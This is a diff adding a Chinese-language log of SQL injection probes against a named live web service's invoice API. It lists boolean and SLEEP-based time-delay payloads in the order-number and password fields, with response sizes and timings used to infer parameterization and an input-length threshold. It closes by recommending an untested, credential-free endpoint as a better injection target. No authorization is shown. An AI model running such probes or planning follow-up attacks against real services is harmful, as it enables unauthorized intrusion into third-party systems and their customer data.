@@ -1,0 +1,29 @@
+POST https://cardora-ai.hazewang.cn/api/invoice-applications
+Content-Type: application/json
+Origin: https://cardora-ai.hazewang.cn
+
+固定字段：contact=<自有订单邮箱>、titleType=PERSONAL、invoiceTitle=..、recipientEmail=..、invoiceAmount=50.00
+
+A. orderNo（每发 ≤32 字符，否则被 61B 格式门吞）
+  CO757929640722432                        -> 200/88B 凭证不正确   (真单基线)
+  CO757929640722432'                       -> 200/52B 订单不存在
+  CO757929640722432' AND '1'='1            -> 200/52B 订单不存在
+  CO757929640722432' AND '1'='2            -> 200/52B 订单不存在
+  ⇒ 三发同形 = 参数化（若拼接则 true 分支应回 88B）
+
+B. queryPassword（titleType 必须 PERSONAL）
+  CdQb223344                               -> 200/88B  (基线)
+  CdQb223344'                              -> 200/88B
+  CdQb223344' AND '1'='1                   -> 200/88B
+  CdQb223344' AND '1'='2                   -> 200/88B
+  CdQb223344' AND SLEEP(3) AND '1'='1      -> 200/88B / 1.296s（无 3s 时延）
+  CdQb223344' AND SLEEP(7) AND '1'='1      -> 200/88B / 1.088s（无 7s 时延）
+  ⇒ 布尔同形 + 时延不线性 = 参数化
+
+C. 格式门阈值
+  CO757929640722432' AND '1'='1                    (30 字符) -> 通过（52B）
+  CO757929640722432' AND SLEEP(3) AND '1'='1       (44 字符) -> 61B 订单号格式不正确
+  ⇒ 阈值落在 31~44 之间
+
+未测但更好的注入靶点（同族、无凭证门）：POST /api/manual-registrations/verify 的 orderNo 查同一订单表，
+真单直接 85B「该订单不是人工处理订单」、假单 52B、格式非法 61B —— 真假分支天然分离，且没有 queryPassword 干扰。
